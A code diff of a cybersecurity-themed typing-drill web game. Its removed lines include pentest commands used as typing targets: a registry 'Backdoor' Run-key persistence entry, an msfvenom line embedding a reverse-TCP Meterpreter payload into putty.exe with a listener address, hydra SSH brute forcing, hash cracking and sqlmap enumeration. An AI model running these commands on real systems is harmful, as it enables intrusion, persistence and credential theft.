-  { cat:'pentest', cmd:'reg add "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "Backdoor" /t REG_SZ /d "C:\\Windows\\Tasks\\shell.exe" /f', meaning:'Inject persistent application paths inside global Windows system boot registers' },
-  { cat:'pentest', cmd:'msfvenom -p windows/patchupmeterpreter/reverse_tcp LHOST=10.10.14.2 LPORT=4444 -x putty.exe -k -f exe > patched.exe', meaning:'Inject an executable reverse stager payload directly into a legitimate third-party binary' },
-  { cat:'pentest', cmd:'ghidra', meaning:'Launch a software reverse-engineering suite to dissect binaries and find hidden logic exploits' },
-  { cat:'pentest', cmd:'mitmproxy -p 8080', meaning:'Intercept running data sequences traversing local client setups to modify parameters live' },
-  { cat:'pentest', cmd:'ffuf -u http://bank.local/FUZZ -w common.txt', meaning:'Fuzz web server entry pathways tracking resource discovery arrays' },
-  { cat:'pentest', cmd:'msfconsole', meaning:'Launch standardized automated vulnerability deployment interfaces' },
-  { cat:'pentest', cmd:'hydra -l admin -P rockyou.txt ssh://10.10.10.1', meaning:'Brute force secure terminal entrances deploying target dictionary lines' },
-  { cat:'pentest', cmd:'hashcat -m 0 -a 0 hashes.txt rockyou.txt', meaning:'Crack password hash strings utilizing computational hardware pipelines' },
-  { cat:'pentest', cmd:'sqlmap -u "http://target.com/page?id=1" --dbs', meaning:'Enumerate structured backend databases mapping target logic parameters' },
-  { cat:'pentest', cmd:'linpeas.sh', meaning:'Run automated evaluation sequences checking escalation entry targets' },
-  { cat:'forensics', cmd:'volatility -f memory.dmp imageinfo', meaning:'Analyze structural signatures inside volatile dump image systems' },
-  { cat:'forensics', cmd:'binwalk -e firmware.bin', meaning:'Scan file binaries searching for hidden systemic inner architectures' },
-  { cat:'forensics', cmd:'exiftool image.jpg', meaning:'Extract camera parameters and geographic context from data tags' },
-  { cat:'forensics', cmd:'strings -n 8 binary.exe | grep -i password', meaning:'Isolate textual structures tracking password identifiers within raw files' }
-];
-
-const ALL_COMMANDS = [...COMMANDS];
-
-// ═══════════════════════════════════════════════
-// APP STATE
-// ═══════════════════════════════════════════════
-let queue=[]; let currentIndex=0; let currentCommand=null; let currentCategory='all';
-let typedCount=0; let errorCount=0; let correctCount=0; let totalAttempted=0;
-let streak=0; let score=0; let sessionStart=null; let history=[];
-let timerInterval=null; let charStart=null; let lastErrorPos=-1;
-
-// ═══════════════════════════════════════════════
-// INIT
-// ═══════════════════════════════════════════════
 function startApp() {
   document.getElementById('welcome').classList.add('hidden');
-  buildQueue(); loadCommand(); focusInput();
-  sessionStart=Date.now();
-  timerInterval=setInterval(updateWPM,500);
   initTicker();
-  initMotivationSpace(); // Kick off the space-filling quotes engine
+  initMotivationSpace();
+  resetTestState(true);
 }
 
 document.addEventListener('keydown', e => {
-  const welcome=document.getElementById('welcome');
-  if (!welcome.classList.contains('hidden')) {
-    if (e.key.length===1||e.key==='Enter') startApp();
+  const w = document.getElementById('welcome');
+  if (w && !w.classList.contains('hidden') && (e.key.length === 1 || e.key === 'Enter')) {
+    startApp();
   }
 });
 
-function buildQueue() {
-  let pool=currentCategory==='all'?[...ALL_COMMANDS]:ALL_COMMANDS.filter(c=>c.cat===currentCategory);
-  queue=shuffle_arr([...pool]); currentIndex=0;
+function setDuration(mins, btn) {
+  selectedMinutes = mins;
+  document.querySelectorAll('.dur-btn').forEach(b => b.classList.remove('active'));
+  btn.classList.add('active');
+  resetTestState(false);
 }
 
-function focusInput() { 
-  const input = document.getElementById('ghost-input');
-  if(input) input.focus(); 
+function setCategory(cat, btn) {
+  currentCategory = cat;
+  document.querySelectorAll('.cat-btn').forEach(b => b.classList.remove('active'));
+  btn.classList.add('active');
+  document.getElementById('cat-badge-title').textContent = cat.toUpperCase();
+  resetTestState(false);
 }
 
-// ═══════════════════════════════════════════════
-// LOAD COMMAND
-// ═══════════════════════════════════════════════
-function loadCommand() {
-  if (currentIndex>=queue.length) buildQueue();
-  currentCommand=queue[currentIndex];
-  typedCount=0; errorCount=0; charStart=null; lastErrorPos=-1;
-
-  document.getElementById('meaning-text').textContent=currentCommand.meaning;
-  document.getElementById('cat-badge-title').textContent=currentCommand.cat.toUpperCase();
-  document.getElementById('cmd-number').textContent='#'+String(currentIndex+1).padStart(3,'0');
-
-  renderChars('');
-  document.getElementById('ghost-input').value='';
-  document.getElementById('result-flash').className='result-flash';
-  document.getElementById('progress-fill').style.width='0%';
-  document.getElementById('progress-fill2').style.width='0%';
-  
-  // Reset Hint Text
-  const hint = document.getElementById('typing-hint-text');
-  if(hint) hint.textContent = 'type command above · ESC/DEL to skip';
-
-  const card=document.getElementById('typing-card');
-  card.classList.remove('shake');
+function restartSession() {
+  resetTestState(false);
 }
 
-// ═══════════════════════════════════════════════
-// CHAR RENDERING 
-// ═══════════════════════════════════════════════
-function renderChars(typed) {
-  const cmd=currentCommand.cmd;
-  const display=document.getElementById('cmd-display');
-  let html='';
-  for (let i=0;i<cmd.length;i++) {
-    const raw=cmd[i]; const ch=raw===' '?'&nbsp;':raw;
-    if (i<typed.length) {
-      const cls=typed[i]===raw?'correct':'wrong';
-      html+=`<span class="char ${cls}">${ch}</span>`;
-    } else if (i===typed.length) {
-      html+=`<span class="char pending cursor">${ch}</span>`;
-    } else {
-      html+=`<span class="char pending">${ch}</span>`;
+function closeModalAndRestart() {
+  document.getElementById('results-modal').classList.remove('open');
+  resetTestState(false);
+}
+
+function resetTestState(keepFocusIfWelcome) {
+  clearInterval(countdownTimer);
+  countdownTimer = null;
+  sessionStarted = false;
+  sessionEnded = false;
+  activeStartTime = null;
+
+  timeRemaining = selectedMinutes * 60;
+  correctCommands = 0;
+  wrongCommands = 0;
+  totalSubmittedCommands = 0;
+  streak = 0;
+  score = 0;
+  bankedNetChars = 0;
+  totalTypedChars = 0;
+  totalWrongChars = 0;
+  for (const k of Object.keys(missedCharMap)) delete missedCharMap[k];
+
+  streamCommands = [];
+  activeCmdIdx = 0;
+  appendRandomCommands(24);
+
+  const inp = document.getElementById('cmd-input');
+  inp.value = '';
+  inp.disabled = false;
+  inp.classList.remove('has-error');
+
+  document.getElementById('result-flash').className = 'result-flash';
+  document.getElementById('r-history-list').innerHTML = '<div class="empty-history">// no commands submitted yet</div>';
+  document.getElementById('session-info').textContent = `AGABA52 · ${selectedMinutes}M READY`;
+
+  updateTimerDisplay();
+  updateExplanationForActiveCommand();
+  renderStream();
+  updateLiveStats();
+  if (!keepFocusIfWelcome) focusInput();
+}
+
+function focusInput() {
+  const inp = document.getElementById('cmd-input');
+  if (inp && !inp.disabled) inp.focus();
+}
+
+function startCountdownIfNeeded() {
+  if (sessionStarted || sessionEnded) return;
+  sessionStarted = true;
+  activeStartTime = Date.now();
+  document.getElementById('session-info').textContent = `AGABA52 · ${selectedMinutes}M LIVE`;
+
+  countdownTimer = setInterval(() => {
+    timeRemaining--;
+    updateTimerDisplay();
+    updateLiveStats();
+    if (timeRemaining <= 0) {
+      timeRemaining = 0;
+      updateTimerDisplay();
+      finishSession();
     }
-  }
-  if (typed.length>cmd.length) {
-    for (let i=cmd.length;i<typed.length;i++) html+=`<span class="char extra">${typed[i]}</span>`;
-  }
-  if (typed.length>=cmd.length) html+=`<span class="cursor-end"></span>`;
-  display.innerHTML=html;
+  }, 1000);
 }
 
-// ═══════════════════════════════════════════════
-// INPUT HANDLING & INTERACTIVE ERROR HINTING
-// ═══════════════════════════════════════════════
-function handleInput() {
-  const inp=document.getElementById('ghost-input');
-  const typed=inp.value;
-  const cmd=currentCommand.cmd;
-  if (!charStart) charStart=Date.now();
-  const pos=typed.length-1;
-  if (pos>=0) {
-    if (typed[pos]===cmd[pos]) { if(pos!==lastErrorPos) playCorrect(); }
-    else {
-      if (pos!==lastErrorPos) {
-        playWrong(); lastErrorPos=pos;
-        const card=document.getElementById('typing-card');
-        card.classList.remove('shake'); void card.offsetWidth; card.classList.add('shake');
+function updateTimerDisplay() {
+  const mins = Math.floor(timeRemaining / 60);
+  const secs = timeRemaining % 60;
+  const formatted = `${String(mins).padStart(2, '0')}:${String(secs).padStart(2, '0')}`;
+  document.getElementById('timer-val').textContent = formatted;
+  const totalSec = selectedMinutes * 60;
+  const pct = totalSec > 0 ? Math.max(0, (timeRemaining / totalSec) * 100) : 0;
+  document.getElementById('timer-progress').style.width = pct + '%';
+}
+
+function updateExplanationForActiveCommand() {
+  const cmdObj = streamCommands[activeCmdIdx];
+  if (!cmdObj) return;
+  document.getElementById('stream-pos').textContent = `CMD ${activeCmdIdx + 1}`;
+  document.getElementById('active-cmd-pill').textContent = cmdObj.cmd;
+  document.getElementById('meaning-text').textContent = cmdObj.meaning;
+}
+
+function renderStream() {
+  const container = document.getElementById('cmd-stream');
+  const currentTyped = document.getElementById('cmd-input').value;
+  let html = '';
+
+  streamCommands.forEach((item, idx) => {
+    let blockClass = 'stream-cmd';
+    let typedForItem = '';
+
+    if (idx < activeCmdIdx) {
+      blockClass += item.status === 'ok' ? ' done-ok' : ' done-err';
+      typedForItem = item.typedSnapshot;
+    } else if (idx === activeCmdIdx) {
+      blockClass += ' active-cmd';
+      typedForItem = currentTyped;
+    }
+
+    let charsHtml = '';
+    const target = item.cmd;
+    for (let i = 0; i < target.length; i++) {
+      const raw = target[i];
+      const dispChar = raw === ' ' ? '&nbsp;' : escapeHtml(raw);
+      if (idx < activeCmdIdx) {
+        if (i < typedForItem.length) {
+          const cls = typedForItem[i] === raw ? 'correct' : 'wrong';
+          charsHtml += `<span class="char ${cls}">${dispChar}</span>`;
+        } else {
+          // Missed characters on a submitted command show in red
+          charsHtml += `<span class="char wrong">${dispChar}</span>`;
+        }
+      } else if (idx === activeCmdIdx) {
+        if (i < typedForItem.length) {
+          const cls = typedForItem[i] === raw ? 'correct' : 'wrong';
+          charsHtml += `<span class="char ${cls}">${dispChar}</span>`;
+        } else if (i === typedForItem.length) {
+          charsHtml += `<span class="char pending cursor">${dispChar}</span>`;
+        } else {
+          charsHtml += `<span class="char pending">${dispChar}</span>`;
+        }
+      } else {
+        charsHtml += `<span class="char pending">${dispChar}</span>`;
       }
     }
+
+    if (idx === activeCmdIdx && typedForItem.length > target.length) {
+      for (let i = target.length; i < typedForItem.length; i++) {
+        charsHtml += `<span class="char extra">${escapeHtml(typedForItem[i])}</span>`;
+      }
+      charsHtml += `<span class="cursor-end"></span>`;
+    }
+
+    html += `<span id="stream-cmd-${idx}" class="${blockClass}">${charsHtml}</span>`;
+  });
+
+  container.innerHTML = html;
+  const activeEl = document.getElementById(`stream-cmd-${activeCmdIdx}`);
+  if (activeEl) {
+    activeEl.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
   }
-  
-  let errors=0;
-  for (let i=0;i<typed.length;i++) if(i<cmd.length&&typed[i]!==cmd[i]) errors++;
-  errorCount=errors; typedCount=typed.length;
-  renderChars(typed);
-  document.getElementById('err-val').textContent=errors;
-  
-  // Dynamic User Hint logic (Tells user exactly how to fix mistakes)
-  const hint = document.getElementById('typing-hint-text');
-  if (hint) {
-    if (errors > 0 || typed.length > cmd.length) {
-      hint.innerHTML = '<span style="color:var(--kali-red);font-weight:700;">[!] Error detected: Press BACKSPACE ⌫ to fix</span>';
-    } else {
-      hint.textContent = 'type command above · ESC/DEL to skip';
+}
+
+function handleInput() {
+  if (sessionEnded) return;
+  startCountdownIfNeeded();
+
+  const inp = document.getElementById('cmd-input');
+  const typed = inp.value;
+  const target = streamCommands[activeCmdIdx].cmd;
+
+  let anyWrong = false;
+  for (let i = 0; i < typed.length; i++) {
+    if (i >= target.length || typed[i] !== target[i]) {
+      anyWrong = true;
+      break;
     }
   }
 
-  const correctChars=typed.split('').filter((c,i)=>i<cmd.length&&c===cmd[i]).length;
-  const pct=Math.min(100,(correctChars/cmd.length)*100);
-  document.getElementById('progress-fill').style.width=pct+'%';
-  document.getElementById('progress-fill2').style.width=pct+'%';
-  
-  if (typed===cmd) onCorrect();
+  inp.classList.toggle('has-error', anyWrong);
+  if (typed.length > 0) {
+    if (anyWrong) playWrong();
+    else playCorrect();
+  }
+
+  renderStream();
+  updateLiveStats();
 }
 
 function handleKey(e) {
-  if (e.key==='Enter') {
-    const typed=document.getElementById('ghost-input').value;
-    if (typed!==currentCommand.cmd) onWrong(typed,currentCommand.cmd);
+  if (sessionEnded) return;
+  if (e.key === 'Enter') {
+    e.preventDefault();
+    submitCurrentCommand();
+  } else if (e.key === 'Escape') {
+    e.preventDefault();
+    skipCurrentCommand();
   }
-  // Upgraded: Press ESC or Delete key to skip command entirely
-  if (e.key==='Escape' || e.key==='Delete') skipCommand();
-  if (e.key==='Tab') { e.preventDefault(); skipCommand(); }
 }
 
-function onCorrect() {
-  correctCount++; totalAttempted++; streak++;
-  const acc=Math.round((1-(errorCount/Math.max(1,typedCount)))*100);
-  const timeBonus=charStart?Math.max(0,Math.round(300/(((Date.now()-charStart)/1000)+1))):0;
-  const pts=10+Math.round(acc/10)+timeBonus;
-  score+=pts;
-  playSuccess();
-  const display=document.getElementById('cmd-display');
-  const rect=display.getBoundingClientRect();
-  spawnBurst(rect.left+rect.width/2,rect.top+rect.height/2);
-  const card=document.getElementById('typing-card');
-  card.classList.add('glow-correct'); setTimeout(()=>card.classList.remove('glow-correct'),700);
-  const flash=document.getElementById('result-flash');
-  flash.className='result-flash correct-flash';
-  flash.innerHTML=`✓ CORRECT &nbsp;·&nbsp; +${pts}pts &nbsp;·&nbsp; ${streak}🔥 streak`;
-  addHistory(currentCommand,true);
-  updateMetrics();
-  setTimeout(()=>{ currentIndex++; loadCommand(); focusInput(); },700);
-}
+function recordMistakesForCommand(typed, target) {
+  const maxLen = Math.max(typed.length, target.length);
+  let wrongHere = 0;
+  let matchingHere = 0;
 
-function onWrong(typed,expected) {
-  totalAttempted++; streak=0;
-  playFail();
-  const card=document.getElementById('typing-card');
-  card.classList.remove('shake'); void card.offsetWidth; card.classList.add('shake');
-  const flash=document.getElementById('result-flash');
-  flash.className='result-flash wrong-flash';
-  flash.innerHTML=`✗ WRONG &nbsp;·&nbsp; <span style="color:rgba(255,0,60,0.8);font-size:12px; font-weight: 500;">Expected: ${escapeHtml(expected.substring(0,40))}${expected.length>40?'...':''}</span>`;
-  addHistory(currentCommand,false);
-  updateMetrics();
-}
-
-// ═══════════════════════════════════════════════
-// CONTROLS
-// ═══════════════════════════════════════════════
-function skipCommand() { currentIndex++; loadCommand(); focusInput(); }
-
-function setCategory(cat,btn) {
-  currentCategory=cat;
-  document.querySelectorAll('.cat-btn').forEach(b=>b.classList.remove('active'));
-  btn.classList.add('active');
-  buildQueue(); loadCommand(); focusInput();
-}
-
-// ═══════════════════════════════════════════════
-// METRICS
-// ═══════════════════════════════════════════════
-function updateMetrics() {
-  const acc=totalAttempted>0?Math.round((correctCount/totalAttempted)*100):null;
-  const accStr=acc!==null?acc+'%':'—';
-  document.getElementById('acc-val').textContent=accStr;
-  document.getElementById('correct-val').textContent=correctCount;
-  document.getElementById('score-val').textContent=score;
-  document.getElementById('r-acc').textContent=accStr;
-  document.getElementById('r-acc').className='r-score-val'+(acc===null?'':(acc>=85?' good':acc>=60?' warn':' bad'));
-  document.getElementById('r-score').textContent=score;
-  document.getElementById('r-streak').textContent=streak;
-  document.getElementById('r-attempted').textContent=totalAttempted;
-}
-
-function updateWPM() {
-  if (!sessionStart||correctCount===0) return;
-  const mins=(Date.now()-sessionStart)/60000;
-  const totalChars=history.filter(h=>h.correct).reduce((s,h)=>s+h.cmd.length,0);
-  const wpm=Math.round((totalChars/5)/mins);
-  document.getElementById('wpm-val').textContent=wpm;
-  document.getElementById('r-wpm').textContent=wpm;
-  document.getElementById('r-wpm').className='r-score-val'+(wpm>=40?' good':wpm>=20?' warn':'');
-}
-
-// ═══════════════════════════════════════════════
-// HISTORY — STRICT 3 COMMAND CAPACITY LIMIT
-// ═══════════════════════════════════════════════
-function addHistory(cmdObj,correct) {
-  history.unshift({cmd:cmdObj.cmd,cat:cmdObj.cat,correct});
-  if (history.length>50) history.pop();
-  const list=document.getElementById('r-history-list');
-  list.querySelectorAll('.empty-history').forEach(e=>e.remove());
-  
-  const item=document.createElement('div');
-  item.className='r-history-item '+(correct?'h-correct':'h-wrong');
-  item.innerHTML=`<span class="h-icon">${correct?'✓':'✗'}</span><span class="h-cmd">${escapeHtml(cmdObj.cmd)}</span><span class="h-cat">${cmdObj.cat}</span>`;
-  
-  list.insertBefore(item,list.firstChild);
-  
-  while (list.children.length > 3) {
-    list.lastChild.remove();
+  for (let i = 0; i < maxLen; i++) {
+    const exp = target[i] ?? '[END]';
+    const got = typed[i];
+    if (i < target.length && got === target[i]) {
+      matchingHere++;
+    } else if (got !== undefined) {
+      wrongHere++;
+      const keyLabel = exp === ' ' ? 'SPACE' : exp;
+      missedCharMap[keyLabel] = (missedCharMap[keyLabel] || 0) + 1;
+    } else {
+      // Unreached expected character when submitted early
+      wrongHere++;
+      const keyLabel = exp === ' ' ? 'SPACE' : exp;
+      missedCharMap[keyLabel] = (missedCharMap[keyLabel] || 0) + 1;
+    }
   }
 
-  addFeedItem(correct?`✓ <code>${escapeHtml(cmdObj.cmd.substring(0,40))}${cmdObj.cmd.length>40?'...':''}</code>`:`✗ missed: <code>${escapeHtml(cmdObj.cmd.substring(0,35))}</code>`, correct?'DONE':'MISS');
+  totalTypedChars += Math.max(1, typed.length);
+  totalWrongChars += wrongHere;
+  const netForCmd = Math.max(0, matchingHere - wrongHere);
+  bankedNetChars += netForCmd;
+  return { wrongHere, matchingHere };
 }
 
-function addFeedItem(text,tag='SYSTEM') {
-  const item=document.createElement('div');
-  item.className='feed-item';
-  const tagEl=document.createElement('span'); tagEl.className='tag'; tagEl.textContent=tag;
-  const txt=document.createElement('div'); txt.style.flex='1'; txt.innerHTML=text;
-  item.appendChild(tagEl); item.appendChild(txt);
-  const feed=document.getElementById('feed');
+function submitCurrentCommand() {
+  startCountdownIfNeeded();
+  const inp = document.getElementById('cmd-input');
+  const typed = inp.value;
+  const cmdObj = streamCommands[activeCmdIdx];
+  const target = cmdObj.cmd;
+
+  totalSubmittedCommands++;
+  cmdObj.typedSnapshot = typed;
+
+  const { wrongHere } = recordMistakesForCommand(typed, target);
+  const isExactMatch = typed === target;
+
+  const flash = document.getElementById('result-flash');
+  if (isExactMatch) {
+    cmdObj.status = 'ok';
+    correctCommands++;
+    streak++;
+    score += 15 + streak * 2;
+    playSuccess();
+    const streamBox = document.getElementById('cmd-stream');
+    const rect = streamBox.getBoundingClientRect();
+    spawnBurst(rect.left + rect.width / 2, rect.top + rect.height / 2);
+    flash.className = 'result-flash correct-flash';
+    flash.textContent = `✓ COMMAND MATCHED · +${15 + streak * 2} PTS · STREAK ${streak}`;
+    addHistory(cmdObj, true);
+    addFeedItem(`✓ <code>${escapeHtml(target.slice(0, 46))}</code>`, 'DONE');
+  } else {
+    cmdObj.status = 'err';
+    wrongCommands++;
+    streak = 0;
+    playWrong();
+    const card = document.getElementById('typing-card');
+    card.classList.remove('shake');
+    void card.offsetWidth;
+    card.classList.add('shake');
+    flash.className = 'result-flash wrong-flash';
+    flash.textContent = `✗ MISMATCH (${wrongHere} error${wrongHere === 1 ? '' : 's'}) · Expected: ${target.slice(0, 48)}${target.length > 48 ? '...' : ''}`;
+    addHistory(cmdObj, false);
+    addFeedItem(`✗ <code>${escapeHtml(target.slice(0, 42))}</code>`, 'MISS');
+  }
+
+  inp.value = '';
+  inp.classList.remove('has-error');
+  activeCmdIdx++;
+
+  if (streamCommands.length - activeCmdIdx < 12) {
+    appendRandomCommands(15);
+  }
+
+  updateExplanationForActiveCommand();
+  renderStream();
+  updateLiveStats();
+}
+
+function skipCurrentCommand() {
+  const inp = document.getElementById('cmd-input');
+  inp.value = '';
+  inp.classList.remove('has-error');
+  streamCommands.splice(activeCmdIdx, 1, ...getPool().slice(0, 1));
+  const pick = getPool()[Math.floor(Math.random() * getPool().length)];
+  streamCommands[activeCmdIdx] = { ...pick, status: 'pending', typedSnapshot: '' };
+  updateExplanationForActiveCommand();
+  renderStream();
+}
+
+function updateLiveStats() {
+  const elapsedSec = activeStartTime
+    ? Math.max(1, (Date.now() - activeStartTime) / 1000)
+    : 1;
+  const elapsedMin = elapsedSec / 60;
+
+  // Standard WPM: 5 keystrokes = 1 word (net characters / 5 / minutes)
+  const wpm = activeStartTime
+    ? Math.max(0, Math.round((bankedNetChars / 5) / elapsedMin))
+    : 0;
+
+  const cpm = activeStartTime
+    ? Math.max(0, Math.round(correctCommands / elapsedMin))
+    : 0;
+
+  const acc = totalTypedChars > 0
+    ? Math.max(0, Math.min(100, Math.round(((totalTypedChars - totalWrongChars) / totalTypedChars) * 100)))
+    : 100;
+
+  document.getElementById('wpm-val').textContent = wpm;
+  document.getElementById('acc-val').textContent = acc + '%';
+  document.getElementById('correct-val').textContent = correctCommands;
+  document.getElementById('cpm-val').textContent = cpm;
+
+  document.getElementById('r-wpm').textContent = wpm;
+  document.getElementById('r-acc').textContent = acc + '%';
+  document.getElementById('r-acc').className = 'r-score-val ' + (acc >= 90 ? 'good' : acc >= 75 ? 'warn' : 'bad');
+  document.getElementById('r-score').textContent = score;
+  document.getElementById('r-streak').textContent = streak;
+  document.getElementById('r-attempted').textContent = totalSubmittedCommands;
+}
+
+function finishSession() {
+  if (sessionEnded) return;
+  sessionEnded = true;
+  clearInterval(countdownTimer);
+
+  // Also evaluate any in-progress typing when timer hits 0
+  const inp = document.getElementById('cmd-input');
+  if (inp.value.length > 0 && streamCommands[activeCmdIdx]) {
+    recordMistakesForCommand(inp.value, streamCommands[activeCmdIdx].cmd);
+  }
+  inp.disabled = true;
+
+  const durationMin = Math.max(0.1, selectedMinutes);
+  const netWpm = Math.max(0, Math.round((bankedNetChars / 5) / durationMin));
+  const cpm = Math.max(0, Math.round(correctCommands / durationMin));
+  const acc = totalTypedChars > 0
+    ? Math.max(0, Math.min(100, Math.round(((totalTypedChars - totalWrongChars) / totalTypedChars) * 100)))
+    : 100;
+
+  let rank = 'SCRIPT KIDDIE';
+  if (netWpm >= 75 && acc >= 92) rank = 'ROOT OPERATOR';
+  else if (netWpm >= 55 && acc >= 88) rank = 'RED / SOC SPECIALIST';
+  else if (netWpm >= 35 && acc >= 80) rank = 'SECURITY ANALYST';
+  else if (netWpm >= 20) rank = 'JUNIOR CADET';
+
+  document.getElementById('modal-rank-title').textContent = `TIME UP · RANK: ${rank}`;
+  document.getElementById('modal-summary-sub').textContent =
+    `${selectedMinutes}-Minute Drill (${currentCategory.toUpperCase()}) · Standard 5-keystroke WPM`;
+  document.getElementById('res-wpm').textContent = netWpm;
+  document.getElementById('res-acc').textContent = acc + '%';
+  document.getElementById('res-cpm').textContent = cpm;
+  document.getElementById('res-rw').textContent = `${correctCommands} / ${wrongCommands}`;
+
+  const weakEntries = Object.entries(missedCharMap)
+    .sort((a, b) => b[1] - a[1])
+    .slice(0, 8);
+
+  const weakContainer = document.getElementById('res-weak-keys');
+  if (weakEntries.length === 0) {
+    weakContainer.innerHTML = '<span class="weak-chip" style="border-color:rgba(57,255,20,0.45)">No weak keys detected — clean run!</span>';
+  } else {
+    weakContainer.innerHTML = weakEntries
+      .map(([ch, cnt]) => `<span class="weak-chip">Key <strong>${escapeHtml(ch)}</strong> · ${cnt} miss${cnt === 1 ? '' : 'es'}</span>`)
+      .join('');
+  }
+
+  document.getElementById('results-modal').classList.add('open');
+}
+
+function addHistory(cmdObj, ok) {
+  const list = document.getElementById('r-history-list');
+  list.querySelectorAll('.empty-history').forEach(e => e.remove());
+  const item = document.createElement('div');
+  item.className = 'r-history-item ' + (ok ? 'h-correct' : 'h-wrong');
+  item.innerHTML = `<span class="h-icon">${ok ? '✓' : '✗'}</span><span class="h-cmd">${escapeHtml(cmdObj.cmd)}</span><span class="h-cat">${cmdObj.cat}</span>`;
+  list.insertBefore(item, list.firstChild);
+  while (list.children.length > 3) list.lastChild.remove();
+}
+
+function addFeedItem(htmlText, tag = 'SYSTEM') {
+  const item = document.createElement('div');
+  item.className = 'feed-item';
+  item.innerHTML = `<span class="tag">${escapeHtml(tag)}</span><div style="flex:1">${htmlText}</div>`;
+  const feed = document.getElementById('feed');
   feed.prepend(item);
-  while(feed.children.length>4) feed.lastChild.remove();
+  while (feed.children.length > 3) feed.lastChild.remove();
 }
 
-// ═══════════════════════════════════════════════
-// UTILS
-// ═══════════════════════════════════════════════
-function escapeHtml(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;') }
+function escapeHtml(s) {
+  return String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+}
 
-// FOCUS RECOVERY ENGINE
-document.addEventListener('click', (e) => { 
-  const welcome = document.getElementById('welcome');
-  if(welcome && welcome.classList.contains('hidden')) {
+document.addEventListener('click', () => {
+  const w = document.getElementById('welcome');
+  const m = document.getElementById('results-modal');
+  if (w && w.classList.contains('hidden') && (!m || !m.classList.contains('open'))) {
     focusInput();
   }
 });
